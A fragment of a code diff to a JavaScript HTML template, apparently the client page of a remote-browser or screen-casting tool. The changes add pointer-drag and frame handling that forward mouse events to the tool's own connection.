+      if (pDragging) { send({ t: "mm", x: absX(info, e.clientX), y: absY(info, e.clientY) }); }
+    }, true);
+    function endDrag(e, cancelled) {
+      if (!pDown) { return; }
+      if (pDragging) {
+        send({ t: "mu", x: absX(info, e.clientX), y: absY(info, e.clientY) });
+        pDragging = false;
+        suppressClick = Date.now() + 350;
+      }
+      pDown = null;
+    }
+    doc.addEventListener("pointerup", function (e) { endDrag(e, false); }, true);
+    doc.addEventListener("pointercancel", function (e) { endDrag(e, true); }, true);
+  }
+
+  callTopHandlers();
 
   document.addEventListener("keyup", function (e) {
     if (!castOn) { return; }
@@ -661,10 +999,6 @@ const bitmShellHTML = `<!doctype html>
     if (e.shiftKey && !dx) { dx = dy; dy = 0; }
     send({ t: "w", x: e.clientX, y: e.clientY, d: dy, dx: dx });
   }, { passive: false, capture: true });
-
-  function mods(e) {
-    return (e.altKey ? 1 : 0) | (e.ctrlKey ? 2 : 0) | (e.metaKey ? 4 : 0) | (e.shiftKey ? 8 : 0);
-  }
 
   if (kbd) {
     kbd.addEventListener("input", function () {
@@ -753,6 +1087,10 @@ const bitmShellHTML = `<!doctype html>
     }, function () { drawing = false; });
   }
 
+  function callTopHandlers() {
+    ensureDocHandlers({ doc: document, win: window, frame: null, idx: -1, prefix: "" });
+  }
+
   connect();
   try {
     if (sessionStorage.getItem("bitmMode") === "http") { setTimeout(useHTTP, 60); }
@@ -766,7 +1104,7 @@ const bitmShellHTML = `<!doctype html>
       if (!t || shown) { return; }
       try {
         var o = JSON.parse(t);
-        if (o && o.h) { apply(o.h, o.u || (location.origin + "/")); hide(); }
+        if (o && o.h) { apply(o.h, o.u || (location.origin + "/"), o.frames || []); hide(); }
       } catch (e) {}
     }).catch(function () {});
   }
